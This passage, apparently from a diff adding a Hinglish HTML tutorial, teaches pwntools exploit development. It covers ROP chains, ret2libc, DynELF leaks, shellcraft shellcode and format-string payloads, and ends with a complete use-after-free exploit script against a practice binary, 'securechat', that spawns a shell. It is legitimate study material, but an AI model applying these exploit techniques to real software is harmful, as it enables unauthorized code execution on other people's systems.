+pop_rdi = rop.find_gadget(['pop rdi', 'ret'])[0]
+print(hex(pop_rdi))</pre>
+</div>
+
+<h5><span class="inline-code">rop.call()</span> — ek function ko "call" karne jaisa likhna</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>rop.call(elf.symbols['debug_shell'])
+payload = b'A' * OFFSET + rop.chain()</pre>
+</div>
+<div class="analogy-box">
+<ul>
+<li><span class="inline-code">rop.call(func, [args])</span> andar-hi-andar sahi <span class="inline-code">pop rdi; ret</span> jaisa gadget khud dhoondh leta hai, arguments ko sahi register mein daalne ki poori chain bana deta hai</li>
+<li><span class="inline-code">rop.chain()</span> us poore planning ko FINAL bytes mein convert kar deta hai — ye wahi bytes hai jo payload mein <span class="inline-code">p64(target)</span> ki jagah jaate hai</li>
+<li>Matlab tujhe khud gadget-address dhoondhna, stack-order sochna, sab manually nahi karna padta — ye SAME concept hai jo humne "pop rdi gadget kyun chahiye" wale explanation mein manually dekha tha, bas ab automated hai</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Real binaries mein manually gadget-dhoondhna 100+ possible gadgets mein se sahi wala chunna time-consuming hota hai — <span class="inline-code">ROP()</span> object isi research ko seconds mein kar deta hai, isiliye har serious exploit-dev session mein ye use hota hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 13 -->
+<details class="card" id="libc">
+<summary>13. libc ELF() aur .search() — ret2libc ke liye address nikalna <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Problem</h4>
+<ul>
+<li>Jab NX ON ho aur binary mein koi seedha "win function" na ho, hum <span class="inline-code">system()</span> jaisa EXISTING libc-function call karwate hai (ret2libc)</li>
+<li>Iske liye do cheezein chahiye: <span class="inline-code">system()</span> ka address, aur <span class="inline-code">"/bin/sh"</span> string ka address</li>
+<li>Dono libc ke ANDAR hi milte hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>libc = ELF('libc.so.6')              # target ki EXACT libc-file (pata lagao kaunsi version chal rahi hai)
+
+system_addr = libc.symbols['system']
+binsh_addr  = next(libc.search(b'/bin/sh\x00'))
+
+print(hex(system_addr), hex(binsh_addr))</pre>
+</div>
+
+<h5><span class="inline-code">.search()</span> kya kar raha hai</h5>
+<div class="analogy-box">
+<ul>
+<li>Socho libc ek bahut badi file hai — usme kahin na kahin <span class="inline-code">"/bin/sh"</span> text chhupa hua hai (kyunki libc khud internally kabhi-kabhi shell chalati hai)</li>
+<li><span class="inline-code">libc.search(b'...')</span> poori file mein us exact byte-sequence ko DHOONDHTA hai, jitni baar milta hai, har jagah ka address deta hai (isiliye <span class="inline-code">next()</span> lagate hai — pehla match le lo)</li>
+</ul>
+</div>
+
+<div class="verify-box">
+<h4 style="margin-top:0;">✅ PIE/ASLR ke saath libc-base set karna</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># Jab tak koi libc-address LEAK nahi hota, libc ka base bhi RANDOM hota hai
+# (ASLR libc ko bhi randomize karta hai, sirf binary ko hi nahi)
+# Ek baar koi libc-function ka REAL address leak ho jaye:
+libc.address = leaked_libc_func_addr - libc.symbols['function_jo_leak_hua']
+system_addr = libc.symbols['system']   # ab ye FINAL address hai</pre>
+</div>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>ret2libc tab sabse zyada use hota hai jab target par koi convenient "win function" na ho (real software mein almost kabhi nahi hota) — tab <span class="inline-code">system("/bin/sh")</span> hi tera "win function" ban jaata hai, kyunki wo libc mein HAMESHA maujood hota hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 14 -->
+<details class="card" id="dynelf">
+<summary>14. DynELF — bina binary ke, sirf leak se, symbol nikalna <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Problem jo ye solve karta hai</h4>
+<ul>
+<li>Card 13 mein humein libc-FILE chahiye thi (<span class="inline-code">libc.so.6</span>) address nikalne ke liye</li>
+<li>Par agar target ki EXACT libc-file tere paas nahi hai (real-world mein bahut common hai) — problem</li>
+<li><span class="inline-code">DynELF</span> sirf ek "leak-function" se, bina file ke, symbol-addresses nikal leta hai — solution</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>def leak(address):
+    # tera apna function jo target se 1 byte memory LEAK karna jaanta hai
+    p.sendline(b'leak ' + p64(address))
+    return p.recv(1)
+
+d = DynELF(leak, elf=ELF('./securechat'))
+system_addr = d.lookup('system', 'libc')</pre>
+</div>
+
+<div class="note-box">
+<ul>
+<li><span class="inline-code">DynELF</span> khud baar-baar tera <span class="inline-code">leak()</span> function call karta hai, memory ko byte-by-byte padh ke libc ka poora structure "reverse-engineer" kar leta hai</li>
+<li>Slow hota hai (kai leak-calls lagte hai), par kaam aata hai jab target ki libc-file tere paas bilkul na ho</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Real remote-targets (jaise tera MiniDNS ka asli server, ya koi real-world device) ki EXACT libc-version milna hamesha aasaan nahi hota — <span class="inline-code">DynELF</span> aisi situations ke liye hai, jaha sirf ek chhota info-leak primitive mila ho.</p>
+</div>
+</div>
+</details>
+
+<!-- 15 -->
+<details class="card" id="shellcode">
+<summary>15. asm()/shellcraft — apna shellcode banana <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Problem jo ye solve karta hai</h4>
+<ul>
+<li>Jab koi protection na ho (NX OFF, stack pe code chal sakta hai), hum seedha stack pe apna CHHOTA sa program ("shellcode") daal ke chala sakte hai — jaise "ek shell khol do"</li>
+<li>Hath se machine-code likhna bahut mushkil hai</li>
+<li>Isliye pwntools ke ready-made templates use karte hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>shellcode = asm(shellcraft.sh())      # "ek shell khol do" ka READY-MADE template
+print(shellcode)                        # raw machine-code bytes
+
+payload = b'A' * OFFSET + shellcode     # isko seedha payload mein daal do</pre>
+</div>
+
+<h5>Dono parts ka kaam alag hai</h5>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Part</th><th>Kya karta hai</th></tr>
+<tr><td><span class="inline-code">shellcraft.sh()</span></td><td>Assembly-CODE ki ek TEXT-string deta hai ("ye instructions chahiye"), khud chalta nahi</td></tr>
+<tr><td><span class="inline-code">asm(...)</span></td><td>Us assembly-text ko ACTUAL machine-code bytes mein convert karta hai (jo CPU directly samajh sakta hai)</td></tr>
+</table>
+</div>
+
+<div class="note-box">
+<h4 style="margin-top:0;">📌 context zaroori hai yahan bhi</h4>
+<p><span class="inline-code">shellcraft</span>/<span class="inline-code">asm()</span> ko pata hona chahiye kis architecture ke liye shellcode banana hai (x86-64 ya ARM) — isiliye <span class="inline-code">context.arch</span> (Card 4) pehle set hona chahiye.</p>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Shellcode sirf tab kaam aata hai jab NX OFF ho — modern real-world software mein NX almost hamesha ON hota hai, isiliye real exploits mein ret2libc/ROP (Card 12-13) zyada common hai, shellcode mostly CTF ke easy-challenges ya embedded/legacy-systems mein hi milta hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 16 -->
+<details class="card" id="fmtstr">
+<summary>16. fmtstr_payload() — format-string bug ka payload <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Context — kab ye kaam aata hai</h4>
+<p>Agar kahi <span class="inline-code">printf(user_input)</span> jaisa code mile (user ka data SEEDHA format-specifier ki jagah chala jaaye), ye ek alag bug-class hai (format-string) jo akela — leak BHI kar sakta hai, aur arbitrary-memory-WRITE bhi. Isका payload manually banana complex hai, isiliye pwntools ek helper deta hai.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>payload = fmtstr_payload(
+    offset=6,                              # kitne %p ke baad tera data stack pe milta hai
+    writes={target_addr: new_value},        # "is address pe ye value likh do"
+)
+p.sendline(payload)</pre>
+</div>
+
+<div class="note-box">
+<ul>
+<li><span class="inline-code">offset</span> nikalna padta hai pehle — <span class="inline-code">%p.%p.%p...</span> jaisa test-input bhejke dekhte hai kitne <span class="inline-code">%p</span> ke baad tera khud ka diya hua pattern wapas dikhta hai</li>
+<li><span class="inline-code">writes</span> dictionary mein jitni chaho utni (address → value) pairs de sakte ho — ek hi call mein multiple jagah overwrite ho sakti hai</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Format-string bug itna powerful hai ki ye akela 3 kaam kar sakta hai:</p>
+<ul>
+<li>Canary leak kar sakta hai</li>
+<li>PIE-base leak kar sakta hai</li>
+<li>GOT-entry overwrite kar sakta hai (jab Full RELRO na ho)</li>
+</ul>
+<p>Isiliye jahan bhi ye bug milta hai, wo exploit-dev ke liye "jackpot" jaisa hota hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 17 -->
+<details class="card" id="fullexploit">
+<summary>17. Putting it together — poora exploit, ek saath <span class="badge badge-red">🔴 MUST MASTER (recap)</span></summary>
+<div class="card-body">
+
+<h4>SecureChat server ka poora exploit, pwntools se</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>from pwn import *
+
+context.binary = './securechat'       # Step 0: pwntools ko target batao
+
+elf = ELF('./securechat')               # Step 1: target function ka address nikalo
+TARGET_ADDR = elf.symbols['debug_shell']
+
+p = process('./securechat')             # Step 2: server chalao (local test)
+
+# Step 3: ek normal user connect karo
+p.sendline(b'connect karan')
+p.recvline()
+
+# Step 4: disconnect karo -- yahan free() hota hai, pointer NULL nahi hota (UAF khula)
+p.sendline(b'disconnect')
+p.recvline()
+
+# Step 5: payload banao -- offset 28 tak junk, phir target address
+OFFSET = 28
+payload = flat(b'A' * OFFSET, TARGET_ADDR)
+
+# Step 6: naya message bhejo -- ye wahi freed memory reuse karta hai, payload likh deta hai
+p.sendline(b'send ' + payload)
+p.recvline()
+
+log.info("Payload bheja, ab reconnect trigger karte hai...")
+
+# Step 7: reconnect -- ab server us corrupt pointer ko CALL karta hai -> debug_shell() chal jaata hai
+p.sendline(b'reconnect')
+
+# Step 8: shell mil gaya -- control le lo
+log.success("Shell milne ki koshish ho rahi hai, interactive mode mein jaa rahe hai")
+p.interactive()</pre>
+</div>
+
+<h5>Recap table — manually vs pwntools, SAB functions jo cover kiye</h5>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Manually (jo pehle seekha)</th><th>Pwntools (shortcut)</th></tr>
+<tr><td>Program chalana</td><td><span class="inline-code">process(...)</span></td></tr>
+<tr><td>Network se connect</td><td><span class="inline-code">remote(...)</span></td></tr>
+<tr><td>Message bhejna</td><td><span class="inline-code">send(...)</span>/<span class="inline-code">sendline(...)</span></td></tr>
+<tr><td>Jawaab padhna</td><td><span class="inline-code">recv()</span>/<span class="inline-code">recvline()</span>/<span class="inline-code">recvuntil()</span>/<span class="inline-code">recvall()</span></td></tr>
+<tr><td>Number → bytes</td><td><span class="inline-code">p64/p32/p16/p8(x)</span></td></tr>
+<tr><td>Bytes → number</td><td><span class="inline-code">u64/u32/u16/u8(b)</span></td></tr>
+<tr><td>Address manually dhoondhna</td><td><span class="inline-code">ELF().symbols/.got/.plt</span></td></tr>
+<tr><td>Offset manually ginna</td><td><span class="inline-code">cyclic()</span>/<span class="inline-code">cyclic_find()</span></td></tr>
+<tr><td>Payload ko haath se jodna</td><td><span class="inline-code">flat(...)</span></td></tr>
+<tr><td>Print se trace karna</td><td><span class="inline-code">log.info/success/warning</span></td></tr>
+<tr><td>Alag se GDB kholna</td><td><span class="inline-code">gdb.attach(p)</span> / <span class="inline-code">pause()</span></td></tr>
+<tr><td>Gadgets manually dhoondhna</td><td><span class="inline-code">ROP(elf)</span>, <span class="inline-code">rop.call()</span>, <span class="inline-code">rop.chain()</span></td></tr>
+<tr><td>libc mein address dhoondhna</td><td><span class="inline-code">ELF('libc.so.6')</span>, <span class="inline-code">.search()</span></td></tr>
+<tr><td>Bina file ke symbol nikalna</td><td><span class="inline-code">DynELF</span></td></tr>
+<tr><td>Hath se shellcode likhna</td><td><span class="inline-code">asm(shellcraft...)</span></td></tr>
+<tr><td>Format-string payload</td><td><span class="inline-code">fmtstr_payload(...)</span></td></tr>
+</table>
+</div>
+
+<div class="note-box">
+<h4 style="margin-top:0;">📌 Sabse zaroori baat</h4>
+<ul>
+<li>Is poore example mein koi NAYI exploit-logic nahi hai — jo tune ticket_desk/library pe seekha (UAF + function-pointer hijack), WAHI logic hai; sirf naam alag hai: "chat server" + "disconnect/reconnect" ki jagah "ticket" + "cancel/reuse"</li>
+<li><strong>Yahi samajhna hai:</strong> real-world mein app chahe koi bhi ho — chat, banking, game — agar isi tarah ka bug mile, SAME process chalta hai</li>
+<li>Jo 16 functions is file mein cover huye, ye poora pwntools nahi hai (library bahut badi hai) — ye wo SUBSET hai jo tera asli goal (zero-day + exploit-dev) ke liye genuinely baar-baar kaam aayega</li>
+</ul>
+</div>
+</div>
+</details>
+
+<script>
+function copyCode(btn){
+  const pre = btn.parentElement.querySelector('pre');
+  const text = pre.innerText;
+  function done(){
+    const old = btn.textContent;
+    btn.textContent = '✅ Copied';
+    btn.classList.add('copied');
+    setTimeout(()=>{ btn.textContent = old; btn.classList.remove('copied'); }, 1500);
+  }
+  if(navigator.clipboard && navigator.clipboard.writeText){
+    navigator.clipboard.writeText(text).then(done).catch(()=>fallbackCopy(text, done));
+  } else {
+    fallbackCopy(text, done);
+  }
+}
+function fallbackCopy(text, cb){
+  const ta = document.createElement('textarea');
+  ta.value = text;
+  ta.style.position = 'fixed';
+  ta.style.opacity = '0';
+  document.body.appendChild(ta);
+  ta.focus();
+  ta.select();
+  try { document.execCommand('copy'); } catch(e) {}
+  document.body.removeChild(ta);
+  cb();
+}
+</script>
+
+</body>
+</html>
